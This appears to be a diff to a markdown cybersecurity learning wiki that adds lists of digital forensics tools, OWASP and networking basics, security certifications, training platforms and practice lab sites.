+- **Oxygen Forensics** – Mobile/computer forensics
+- **ADB** – Android Debug Bridge
+- **Belkasoft Evidence Center** – Multi-platform forensics
+- **Magnet AXIOM** – Digital investigation platform
+
+**Belka GPT:**
+- AI-powered analysis in Belkasoft
+- Automated evidence interpretation
+- Natural language queries for forensic data
+
+### 🎯 VAPT & Network Engineering
+
+**[OWASP Top 10](https://owasp.org/www-project-top-ten/):**
+- Web application security risks
+- Essential for VAPT professionals
+- Updated regularly
+- 🔗 [OWASP Top 10](https://owasp.org/www-project-top-ten/)
+
+**Network Engineering Basics:**
+- All network protocols (TCP/IP, DNS, DHCP, etc.)
+- Firewall configuration
+- Rule creation and management
+- ACL (Access Control Lists)
+
+---
+
 ## 📚 Additional Resources
 
 ### **🔗 Essential Cybersecurity Resources:**
@@ -3183,7 +3288,41 @@ adb shell inotifywait -m -r /sdcard /data/data/com.suspicious.app
 - **Tools:** 100+ pre-installed analysis tools
 - **Documentation:** Extensive guides and tutorials
 
+**XDA Forums**
+- **URL:** https://www.xda-developers.com/
+- **Purpose:** Mobile forensics and Android development
+- **Content:** Latest updates, exploits, forensic techniques
+- **Value:** Community-driven mobile security knowledge
 
+### **🎓 Professional Development:**
+
+**DFIR Certifications:**
+- **GCFE:** GIAC Certified Forensic Examiner
+- **GCFA:** GIAC Certified Forensic Analyst
+- **GCTI:** GIAC Cyber Threat Intelligence
+- **EnCE:** EnCase Certified Examiner
+
+**SOC Operations:**
+- **GCIH:** GIAC Certified Incident Handler
+- **CySA+:** CompTIA Cybersecurity Analyst
+- **Security+:** CompTIA Security+
+
+**VAPT:**
+- **OSCP:** Offensive Security Certified Professional
+- **CEH:** Certified Ethical Hacker
+- **eWPT:** eLearnSecurity Web Penetration Tester
+
+**Online Training Platforms:**
+- **Cybrary:** Free cybersecurity training
+- **Pluralsight:** Technology skill development
+- **TryHackMe:** Gamified cybersecurity learning
+- **HackTheBox:** Penetration testing labs
+
+**Practice Environments:**
+- **VulnHub:** Vulnerable VMs for practice
+- **TryHackMe:** Gamified learning
+- **HackTheBox:** CTF challenges
+- **OverTheWire:** Wargames
 
 ---
 
@@ -3192,6 +3331,17 @@ This wiki is intended for **educational purposes only**. All tools, techniques, 
 
 **📜 License:** This content is provided under the MIT License for educational and research purposes.
 
-**🔄 Last Updated:** August 2025
+**🔄 Last Updated:** December 2024
 
 ---
+
+**🎓 Continuous Learning:**
+- Stay updated with latest CVEs
+- Practice in legal lab environments
+- Join security communities
+- Contribute to open-source tools
+- Maintain ethical standards
+
+---
+
+*Maintained by: Cybersecurity Research Community*
